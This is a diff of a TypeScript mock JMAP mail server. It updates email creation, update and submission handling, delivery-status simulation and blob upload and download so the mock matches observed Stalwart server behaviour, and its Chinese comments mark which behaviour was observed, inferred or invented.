-    list = list.filter((e) => `${e.subject ?? ''} ${e._textValue ?? ''} ${e._htmlValue ?? ''}`.toLowerCase().includes(kw))
+    // 真机搜的是正文全文（不是 preview 那一截），所以这里也从 blob 里把正文取出来比
+    list = list.filter((e) => `${String(e.fields.subject ?? '')} ${bodySearchText(e.structure, blobStore)}`.toLowerCase().includes(kw))
   }
   if (filter.from) {
     const f = String(filter.from).toLowerCase()
-    list = list.filter((e) => (e.from ?? []).some((a) => `${a.name ?? ''} ${a.email ?? ''}`.toLowerCase().includes(f)))
+    list = list.filter((e) => ((e.fields.from as EmailAddress[] | undefined) ?? []).some((a) => `${a.name ?? ''} ${a.email ?? ''}`.toLowerCase().includes(f)))
   }
   if (filter.to) {
     const f = String(filter.to).toLowerCase()
-    list = list.filter((e) => (e.to ?? []).some((a) => `${a.name ?? ''} ${a.email ?? ''}`.toLowerCase().includes(f)))
+    list = list.filter((e) => ((e.fields.to as EmailAddress[] | undefined) ?? []).some((a) => `${a.name ?? ''} ${a.email ?? ''}`.toLowerCase().includes(f)))
   }
-  if (filter.after) list = list.filter((e) => Date.parse(e.receivedAt ?? '') >= Date.parse(String(filter.after)))
-  if (filter.before) list = list.filter((e) => Date.parse(e.receivedAt ?? '') <= Date.parse(String(filter.before)))
+  if (filter.after) list = list.filter((e) => Date.parse(receivedAtOf(e)) >= Date.parse(String(filter.after)))
+  if (filter.before) list = list.filter((e) => Date.parse(receivedAtOf(e)) <= Date.parse(String(filter.before)))
 
-  list.sort((a, b) => Date.parse(b.receivedAt ?? '') - Date.parse(a.receivedAt ?? ''))
+  list.sort((a, b) => Date.parse(receivedAtOf(b)) - Date.parse(receivedAtOf(a)))
 
   if (collapse) {
     const seen = new Set<string>()
     list = list.filter((e) => {
-      const key = String(e.threadId ?? e.id)
+      const key = threadIdOf(e)
       if (seen.has(key)) return false
       seen.add(key)
       return true
@@ -634,80 +846,78 @@ function queryEmails(args: Record<string, unknown>) {
   }
 }
 
-function setEmail(args: Record<string, unknown>, accountId: Id) {
+const alive = (id: Id) => emails.find((e) => e.id === id)
+
+function setEmail(args: Record<string, unknown>, accountId: Id, batch: Batch): Record<string, unknown> {
   const oldState = emailState
-  // ifInState 乐观并发：状态不是最新就整次拒绝（与 Stalwart 的 stateMismatch 一致）
+  // 【实测】ifInState 冲突是方法层 problem：`["error",{type:"stateMismatch"}]`
   const ifInState = args.ifInState as string | null | undefined
-  if (ifInState && ifInState !== emailState) {
-    const ids = Object.keys((args.update ?? args.create ?? {}) as Record<string, unknown>)
-    const fail = { type: 'urn:ietf:params:jmap:core:stateMismatch', canCall: ['Email/get'] }
-    const notUpdated: Record<string, unknown> = {}
-    const notCreated: Record<string, unknown> = {}
-    for (const id of ids) {
-      if (args.update) notUpdated[id] = fail
-      else notCreated[id] = fail
-    }
-    return { accountId, oldState, newState: emailState, created: {}, updated: {}, destroyed: [], notCreated, notUpdated, canCall: ['Email/get'] }
-  }
+  if (ifInState && ifInState !== emailState) throw new StateMismatchError()
+
   const created: Record<string, unknown> = {}
   const updated: Record<string, unknown> = {}
-  // 实测：对象级失败只能放 notUpdated；放进 updated 就等于 mock 比真机宽松，
+  // 实测：对象级失败只能放 notUpdated/notCreated；放进 updated 就等于 mock 比真机宽松，
   // 前端「按 updated 的键判成功」的写法在开发态永远练不到真机那条路径。
   const notUpdated: Record<string, unknown> = {}
   const destroyed: Id[] = []
   const notCreated: Record<string, unknown> = {}
-  const notDestroyed: Id[] = []
+  // 实测：notDestroyed 是**按 id 的对象**（不是 id 数组）
+  const notDestroyed: Record<string, unknown> = {}
 
   const create = args.create as Record<string, Record<string, unknown>> | undefined
   if (create) {
     for (const [cid, body] of Object.entries(create)) {
-      const id = `em-${genId().slice(-10)}`
-      const clientValues = (body.bodyValues as Record<string, { value?: string }> | undefined) ?? {}
-      const textValue = String(clientValues['alt-text']?.value ?? '')
-      const htmlValue = String(clientValues['alt-html']?.value ?? '')
-      const e = email({
-        id,
-        thread: String(body.threadId ?? `th-${id}`),
-        box: Object.keys((body.mailboxIds ?? {}) as Record<string, boolean>)[0] ?? MB.drafts,
-        from: (body.from as EmailAddress[])?.[0] ?? people.me,
-        to: (body.to as EmailAddress[]) ?? [],
-        cc: (body.cc as EmailAddress[]) ?? [],
-        subject: String(body.subject ?? ''),
-        agoMin: Math.max(1, Math.round((Date.now() - NOW) / 60_000) || 1),
-        text: textValue,
-        html: htmlValue,
-        seen: true,
-        inReplyTo: (body.inReplyTo as string[]) ?? [],
-        refs: (body.references as string[]) ?? [],
-        attachments: ((body.bodyStructure as { parts?: Array<Record<string, unknown>> } | undefined)?.parts ?? [])
-          .filter((p) => p.type && !String(p.type).startsWith('multipart') && !String(p.type).startsWith('text'))
-          .map((p) => ({ blobId: String(p.blobId), type: String(p.type), name: String(p.name ?? 'attachment'), size: Number(p.size ?? 0) })),
-      })
-      e.keywords = storedKeywords({ ...(e.keywords ?? {}), ...((body.keywords as Record<string, boolean> | undefined) ?? {}) })
-      e.receivedAt = new Date().toISOString()
-      e.sentAt = e.receivedAt
-      // 保留客户端给的 partId：真实服务器不会替正文部件重新编号
-      const bv = body.bodyValues as Record<string, { partId?: string; value?: string }> | undefined
-      if (bv) {
-        const values: Record<string, { partId: string; value: string }> = {}
-        const t = bv['alt-text']
-        const h = bv['alt-html']
-        if (t) {
-          e.textBody = [{ partId: t.partId ?? 'alt-text', blobId: `blob-${e.id}-text`, size: (t.value ?? '').length, type: 'text/plain' }]
-          values[t.partId ?? 'alt-text'] = { partId: t.partId ?? 'alt-text', value: t.value ?? '' }
-          e._textValue = t.value ?? ''
-        }
-        if (h) {
-          e.htmlBody = [{ partId: h.partId ?? 'alt-html', blobId: `blob-${e.id}-html`, size: (h.value ?? '').length, type: 'text/html' }]
-          values[h.partId ?? 'alt-html'] = { partId: h.partId ?? 'alt-html', value: h.value ?? '' }
-          e._htmlValue = h.value ?? ''
-        }
-        e.bodyValues = values
+      // 【实测④】顶层给 blobId（整封 MIME 导入）被拒
+      if (body.blobId !== undefined) {
+        notCreated[cid] = { type: 'invalidProperties', description: 'Invalid property or value.', properties: ['blobId'] }
+        continue
       }
-      emails = [e, ...emails]
+      // 【实测①②③】部件的字段名、互斥键、blob 引用都在 structure.ts 里判
+      const outcome = interpretBodyStructure(body.bodyStructure, body.bodyValues as BodyValueMap | undefined, blobStore)
+      if (!outcome.ok && outcome.problem) {
+        notCreated[cid] = outcome.problem
+        continue
+      }
+      const id = `em-${genId().slice(-10)}`
+      const at = new Date().toISOString()
+      // 【实测⑥】部件编号由**服务器**重新分配（客户端写的 tp1/hp1 不回显），
+      // 不编号的话读回来每个部件的 partId 都是 null，客户端 bodies.ts 就找不到 bodyValues 的兜底键，
+      // mock 于是「比真机更难用」——那也是替服务器说话，只不过是假话。
+      numberParts(outcome.structure)
+      const wanted = Object.entries((body.mailboxIds as Record<string, boolean> | undefined) ?? {}).filter(([, on]) => on === true)
+      // 未观测：create 不给 mailboxIds 时真机怎么拒（RFC 要求至少一个邮箱）。
+      // mock 宽松地放进草稿箱，只在注释里记账，不假装这是实测。
+      const mailboxIds = wanted.length > 0 ? Object.fromEntries(wanted) : { [MB.drafts]: true }
+      const e: MockEmail = {
+        id,
+        boundary: newBoundary(),
+        structure: outcome.structure,
+        textBody: [],
+        htmlBody: [],
+        attachmentParts: [],
+        fields: {
+          mailboxIds,
+          threadId: body.threadId ? String(body.threadId) : `th-${id}`,
+          messageId: [`<${id}@nexmail.dev>`],
+          inReplyTo: (body.inReplyTo as string[]) ?? [],
+          references: (body.references as string[]) ?? [],
+          from: (body.from as EmailAddress[]) ?? [people.me],
+          to: (body.to as EmailAddress[]) ?? [],
+          cc: (body.cc as EmailAddress[]) ?? [],
+          bcc: (body.bcc as EmailAddress[]) ?? [],
+          sender: [],
+          replyTo: (body.replyTo as EmailAddress[]) ?? [],
+          subject: String(body.subject ?? ''),
+          receivedAt: at,
+          sentAt: String(body.sentAt ?? at),
+          keywords: storedKeywords(body.keywords as Record<string, boolean | null | undefined>),
+        },
+      }
+      emails = [finalize(e), ...emails]
       // 同批次里后一个方法调用可以用 `#cid` 引用这个新建对象（EmailSubmission/set 就这么引用草稿）
-      lastCreatedDraftIds[cid] = id
-      created[cid] = { id, threadId: e.threadId, keywords: e.keywords }
+      batch[cid] = id
+      // 【实测①】就算正文被整段忽略，create 也是**成功**的，created 里只有 id
+      created[cid] = { id }
     }
   }
 
@@ -719,30 +929,25 @@ function setEmail(args: Record<string, unknown>, accountId: Id) {
         notUpdated[id] = { type: 'notFound' }
         continue
       }
+      // 【实测 A11】补丁里只要有一个改不动的键，**整条 update 都不落**（不是半写：
+      // subject+keywords 混发时实测两个都没进去），失败按对象级 invalidProperties 记。
+      const blocked = UPDATE_BLOCKED.find((k) => patch[k] !== undefined)
+      if (blocked) {
+        notUpdated[id] = { type: 'invalidProperties', description: 'Invalid property or value.', properties: [blocked] }
+        continue
+      }
       if (patch.keywords) {
         // 实测：Stalwart 对 keywords 是**整体替换**（发半张表就把其余关键字抹掉），
         // 并且落库成 `$xxx` 形式。之前这里演的是合并语义，于是「点已读顺手取消标星」
         // 这种真机行为在 mock 下永远测不出来——现在照服务器改。
-        e.keywords = storedKeywords(patch.keywords as Record<string, boolean | null>)
+        e.fields.keywords = storedKeywords(patch.keywords as Record<string, boolean | null>)
       }
       if (patch.mailboxIds) {
         const wanted = patch.mailboxIds as Record<string, boolean>
         // 同样是整体替换，且实测 `{a:false,b:true}` 的结果是 `{b:true}`：false 不留在表里
-        e.mailboxIds = Object.fromEntries(Object.entries(wanted).filter(([, on]) => on === true))
+        e.fields.mailboxIds = Object.fromEntries(Object.entries(wanted).filter(([, on]) => on === true))
       }
-      if (patch.subject !== undefined) e.subject = String(patch.subject)
-      const patchBV = patch.bodyValues as Record<string, { partId?: string; value?: string }> | undefined
-      if (patchBV) {
-        e.bodyValues = e.bodyValues ?? {}
-        for (const [pid, v] of Object.entries(patchBV)) {
-          const value = String(v?.value ?? '')
-          const key = v?.partId ?? pid
-          e.bodyValues[key] = { partId: key, value }
-          if (e.textBody?.some((part) => part.partId === key)) e._textValue = value
-          if (e.htmlBody?.some((part) => part.partId === key)) e._htmlValue = value
-        }
-      }
-      // 实测成功形态：updated 的键存在即算成功，值是 null（不是 true、不是对象）
+      // 走到这里说明补丁只有 keywords / mailboxIds（其余的上面已经整条拒掉了），实测这两个可以同批一起写。
       updated[id] = null
     }
   }
@@ -751,7 +956,7 @@ function setEmail(args: Record<string, unknown>, accountId: Id) {
   if (destroy?.length) {
     for (const id of destroy) {
       if (!alive(id)) {
-        notDestroyed.push(id)
+        notDestroyed[id] = { type: 'notFound' }
         continue
       }
       emails = emails.filter((e) => e.id !== id)
@@ -773,63 +978,143 @@ function setEmail(args: Record<string, unknown>, accountId: Id) {
   }
 }
 
-/** 发送：EmailSubmission/set.create，draftId 允许是 `#创建id` 引用 */
-function submissionSet(args: Record<string, unknown>, accountId: Id) {
-  const oldState = emailState
-  const created: Record<string, unknown> = {}
-  const notCreated: Record<string, unknown> = {}
-  const create = args.create as Record<string, { identityId?: Id; emailId?: string; threadId?: Id | null }> | undefined
-  const resolveDraft = (ref: string): MockEmail | undefined => {
-    if (ref.startsWith('#')) {
-      const cid = ref.slice(1)
-      // 同一批次里 Email/set 刚创建的草稿：按 created 映射找
-      const local = lastCreatedDraftIds[cid]
-      return local ? alive(local) : undefined
-    }
-    return alive(ref)
-  }
+/* ---------------------------- EmailSubmission ---------------------------- */
 
-  for (const [cid, body] of Object.entries(create ?? {})) {
-    const draft = body.emailId ? resolveDraft(body.emailId) : undefined
-    if (!draft) {
-      notCreated[cid] = { type: 'urn:ietf:params:jmap:submission:invalidDraftId' }
-      continue
-    }
-    if (!body.identityId) {
-      notCreated[cid] = { type: 'urn:ietf:params:jmap:submission:unknownIdentity' }
-      continue
-    }
-    // 草稿移出 Drafts、进 Sent
-    draft.mailboxIds = { [MB.sent]: true }
-    draft.keywords = storedKeywords({ ...(draft.keywords ?? {}), '\\Seen': true })
-    created[cid] = { id: `sub-${genId().slice(-8)}`, emailId: draft.id, identityId: body.identityId, queueId: `1${genId().slice(0, 6)}`, status: 'pending' }
-    lastCreatedDraftIds[cid] = draft.id
-
-    const destroyAfter = args.onSuccessDestroyEmail as string[] | undefined
-    if (destroyAfter?.length) {
-      for (const ref of destroyAfter) {
-        const e = ref.startsWith('#') ? alive(lastCreatedDraftIds[ref.slice(1)] ?? ref) : alive(ref)
-        if (e) emails = emails.filter((x) => x.id !== e.id)
-      }
-    }
-    const updateAfter = args.onSuccessUpdateEmail as Record<string, Record<string, unknown>> | undefined
-    if (updateAfter) {
-      for (const [ref, patch] of Object.entries(updateAfter)) {
-        const e = resolveDraft(ref)
-        if (!e) continue
-        if (patch.mailboxIds) e.mailboxIds = patch.mailboxIds as Record<Id, boolean>
-        if (patch.keywords) e.keywords = storedKeywords(patch.keywords as Record<string, boolean | null>)
-      }
-    }
-  }
-  emailState = nextState()
-  return { accountId, oldState, newState: emailState, created, updated: {}, destroyed: [], notCreated, notDestroyed: [] }
+interface Submission {
+  id: Id
+  emailId: Id
+  identityId: Id
+  threadId: Id | null
+  queueId: string
+  sendAt: string
+  status: string
+  undoStatus: string
+  deliveryStatus: Record<string, Record<string, string>>
 }
 
-/** Email/set.create 出来的草稿 id，供同批次 EmailSubmission/set 的 `#cid` 解析 */
-const lastCreatedDraftIds: Record<string, Id> = {}
+const submissions: Submission[] = []
+
+/** 本域地址（【编造】按 mock 里的 @nexmail.dev 判；真机的投递结果以真机为准） */
+const LOCAL_DOMAINS = ['nexmail.dev']
+
+/**
+ * ⑪ 投递状态。
+ * 【编造规则】mock 用一条自定的规则演：@nexmail.dev 的收件人投成功，外部域一律 550。
+ * 真机能不能投出去取决于 DNS/MX/网络，绝不要把这条当契约。
+ * 【实测】形状照真机：`{"<收件人地址>":{"delivered":"no","smtpReply":"550 5.1.2 Mailbox does not exist.","displayed":"unknown"}}`，
+ * 成功侧是 `{"delivered":"yes","displayed":"unknown"}`；`delivered` 是 yes/no 这种词，不是布尔。
+ */
+function fakeDeliveryStatus(e: MockEmail): Record<string, Record<string, string>> {
+  const recipients = [...((e.fields.to as EmailAddress[] | undefined) ?? []), ...((e.fields.cc as EmailAddress[] | undefined) ?? []), ...((e.fields.bcc as EmailAddress[] | undefined) ?? [])]
+  const out: Record<string, Record<string, string>> = {}
+  for (const addr of recipients) {
+    const email = (addr.email ?? '').trim().toLowerCase()
+    if (!email) continue
+    const domain = email.split('@')[1] ?? ''
+    out[email] = LOCAL_DOMAINS.includes(domain)
+      ? { delivered: 'yes', displayed: 'unknown' }
+      : { delivered: 'no', smtpReply: '550 5.1.2 Mailbox does not exist.', displayed: 'unknown' }
+  }
+  return out
+}
+
+/**
+ * ⑩ 提交。
+ * 【实测】`EmailSubmission/set.create` **不接受任何级联字段**：`onSuccessUpdateEmail` /
+ * `onSuccessDestroyEmail`（无论放在方法参数还是放在 create 条目里）一律
+ * `notCreated:{"<别名>":{"type":"invalidProperties","description":"Field could not be set.","properties":["onSuccessUpdateEmail"]}}`。
+ * 只给 `{identityId, emailId}` 才成功，而且**草稿不会自动离开 Drafts**（移动要客户端自己补一次 Email/set.update）。
+ * 这与「Email/set 的 onStateChange* 引用不存在的对象时静默忽略」是两回事，别混。
+ */
+function submissionSet(args: Record<string, unknown>, accountId: Id, batch: Batch): Record<string, unknown> {
+  const oldState = submissionState
+  const created: Record<string, unknown> = {}
+  const notCreated: Record<string, unknown> = {}
+  const create = args.create as Record<string, Record<string, unknown>> | undefined
+  const CASCADE = ['onSuccessUpdateEmail', 'onSuccessDestroyEmail']
+  const methodLevel = CASCADE.filter((k) => args[k] !== undefined)
+
+  for (const [cid, body] of Object.entries(create ?? {})) {
+    const rejected = [...methodLevel, ...CASCADE.filter((k) => body[k] !== undefined)]
+    if (rejected.length > 0) {
+      notCreated[cid] = { type: 'invalidProperties', description: 'Field could not be set.', properties: rejected }
+      continue
+    }
+    const refValue = typeof body.emailId === 'string' ? body.emailId : null
+    if (!refValue) {
+      // 【推断】缺/类型不对的 emailId：真机同样按 invalidProperties 拒（properties 指到那个字段）
+      notCreated[cid] = { type: 'invalidProperties', description: 'Field could not be set.', properties: ['emailId'] }
+      continue
+    }
+    // `#别名` 只在同一批次里解析（和真机一致）；真实 id 直接查
+    const draftId = refValue.startsWith('#') ? batch[refValue.slice(1)] : refValue
+    const draft = draftId ? alive(draftId) : undefined
+    if (!draft) {
+      // 【推断】引用不存在的邮件：真机的具体 type 没钉死，这里同样按 invalidProperties 拒
+      notCreated[cid] = { type: 'invalidProperties', description: 'Field could not be set.', properties: ['emailId'] }
+      continue
+    }
+    const identityId = typeof body.identityId === 'string' ? body.identityId : ''
+    if (!identityId) {
+      // 【推断】没有 identity：真机文案未观测，形状与上面同一条路径
+      notCreated[cid] = { type: 'invalidProperties', description: 'Field could not be set.', properties: ['identityId'] }
+      continue
+    }
+    const sendAt = new Date().toISOString()
+    const id = `sub-${genId().slice(-10)}`
+    submissions.unshift({
+      id,
+      emailId: draft.id,
+      identityId,
+      threadId: threadIdOf(draft),
+      queueId: `1${genId().slice(0, 6)}`,
+      sendAt,
+      status: 'pending',
+      undoStatus: 'pending',
+      deliveryStatus: fakeDeliveryStatus(draft),
+    })
+    // 【实测⑩】created 值：{id, sendAt, undoStatus:"pending"}
+    created[cid] = { id, sendAt, undoStatus: 'pending' }
+    // 【实测⑩】这里**故意不动**草稿的 mailboxIds：真机提交后草稿仍留在 Drafts
+    //（实测 Sent 邮箱 totalEmails 仍是 0）。所以客户端必须自己补一次 Email/set.update 移动。
+  }
+
+  if (Object.keys(created).length) submissionState = nextState()
+  return { accountId, oldState, newState: submissionState, created, updated: {}, destroyed: [], notCreated, notUpdated: {}, notDestroyed: {} }
+}
+
+/** ⑪ EmailSubmission/get：要能回 deliveryStatus（形状见 fakeDeliveryStatus 的注释） */
+function submissionGet(args: Record<string, unknown>, accountId: Id): Record<string, unknown> {
+  const props = (args.properties as string[] | undefined) ?? ['id', 'emailId', 'identityId', 'threadId', 'queueId', 'sendAt', 'status', 'undoStatus', 'deliveryStatus', 'deliveryTime']
+  const ids = (args.ids as Id[] | null) ?? submissions.map((s) => s.id)
+  const list: Record<string, unknown>[] = []
+  const notFound: Id[] = []
+  for (const id of ids) {
+    const s = submissions.find((x) => x.id === id)
+    if (!s) {
+      notFound.push(id)
+      continue
+    }
+    const all = { ...s, deliveryTime: null } as unknown as Record<string, unknown>
+    const o: Record<string, unknown> = { id: s.id }
+    for (const p of props) if (p in all) o[p] = all[p]
+    list.push(o)
+  }
+  return { accountId, state: submissionState, list, notFound: notFound.length ? notFound : [] }
+}
 
 /* ------------------------------ mock 注册 ------------------------------ */
+
+/** 读一段上传体：客户端发的是裸 Blob/File（见 api.ts 的 uploadBlob） */
+async function bytesFromUpload(body: unknown): Promise<Uint8Array> {
+  if (typeof body === 'string') return encoder.encode(body)
+  if (body instanceof Blob) return new Uint8Array(await body.arrayBuffer())
+  if (body && typeof body === 'object' && 'size' in body) {
+    // 【编造】只有大小时给这么长的零字节，只为让 size/blobId 是真的
+    return fillerBytes(Number((body as { size?: number }).size ?? 1024))
+  }
+  return new Uint8Array(0)
+}
 
 defineMock([
   {
@@ -902,7 +1187,7 @@ defineMock([
   },
   {
     method: 'GET',
-    // 收件人补全走邮箱台账，不走后台用户表：与 GET /mail/recipients 的真实契约同形状
+    // 收件人补全走邮箱台账，不走后台用户表；与真实契约同形状
     // （只有 email/displayName，没有用户 id、没有凭据）。
     url: '/mail/recipients',
     handler: ({ query }) => {
@@ -937,12 +1222,15 @@ defineMock([
           return mockError(403, 'forbidden account')
         }
       }
+      const batch: Batch = {}
       const methodResponses = req.methodCalls.map(([method, args, callId]) => {
         try {
-          return [method, dispatch(method, args ?? {}), callId]
+          return [method, dispatch(method, args ?? {}, batch), callId]
         } catch (e) {
           // 与真机一致：不认识的筛选条件回方法层 unsupportedFilter，而不是把结果悄悄清空
           if (e instanceof UnsupportedFilterError) return [method, { type: 'unsupportedFilter', description: e.filterName }, callId]
+          // 【实测】ifInState 冲突同样是方法层 problem，type 就是 stateMismatch
+          if (e instanceof StateMismatchError) return [method, { type: 'stateMismatch' }, callId]
           return [method, { type: 'serverError', detail: e instanceof Error ? e.message : String(e) }, callId]
         }
       })
@@ -955,23 +1243,37 @@ defineMock([
   {
     method: 'POST',
     url: '/mail/blob/:accountId',
-    handler: ({ params, body, query }) => {
+    handler: async ({ params, body, query }) => {
       if (params.accountId !== ACCOUNT_ID) return mockError(403, 'forbidden blob account')
-      const size = typeof body === 'object' && body && 'size' in (body as Record<string, unknown>) ? Number((body as { size?: number }).size ?? 0) : 1024
-      // 真实代理按 query 收 type/name（见 internal/mail/jmap/handlers.go），mock 照同样形状回
-      return {
-        blobId: `blob-${genId().slice(-10)}`,
-        size,
-        type: query.type || 'application/octet-stream',
-        name: query.name || 'attachment',
-      }
+      const bytes = await bytesFromUpload(body)
+      const type = String(query.type || 'application/octet-stream')
+      const name = String(query.name || 'attachment')
+      const blobId = blobStore.put(bytes, type, name)
+      // 真实代理按 query 收 type/name（见 internal/mail/jmap/handlers.go），mock 照同样形状回。
+      // 【未观测】真机的上传响应是否带 size/name 没钉死；客户端要读 size（附件行显示与 bodyStructure 上报），
+      // 所以这里给**真实字节数**而不是让调用点拿到 undefined。
+      return { blobId, size: bytes.length, type, name }
     },
   },
   {
-    // 注意：<a href> 直接走浏览器，不经过 axios adapter，所以这条只在真实代理下有意义
     method: 'GET',
+    // ⑨ download：必须返回真的 Blob。
+    // 阅读区与引用块的正文就是这么来的（实测 bodyValues 恒空，正文只能按部件 blobId 下载）；
+    // adapter 返回 JSON 对象时 `data instanceof Blob` 不成立，mock 模式就没有正文。
+    // 走的是 session 自报的 downloadUrl 模板，所以形状与真代理一致。
     url: '/mail/blob/:accountId/:blobId',
-    handler: ({ params, query }) => ({ blobId: params.blobId, type: query.type ?? 'application/octet-stream', name: query.name ?? null, note: 'mock 不返回二进制，附件下载请用真实代理' }),
+    handler: ({ params, query }) => {
+      if (params.accountId !== ACCOUNT_ID) return mockError(403, 'forbidden blob account')
+      const rec = blobMap.get(params.blobId)
+      // 未知 blobId：真机是 404，客户端会把它当「这一侧没正文」继续渲染头部
+      if (!rec) return mockError(404, 'blob not found')
+      const mime = String(query.type || rec.type || 'application/octet-stream')
+      // 复制一份再包：Blob 要的是 ArrayBuffer 上的视图（TS 的 typed-array 泛型），
+      // 也让返回的 Blob 与 mock 内部存储彻底脱钩，调用方怎么读都不影响服务器状态。
+      const copy = new Uint8Array(rec.bytes.length)
+      copy.set(rec.bytes)
+      return new Blob([copy], { type: mime })
+    },
   },
   {
     method: 'POST',
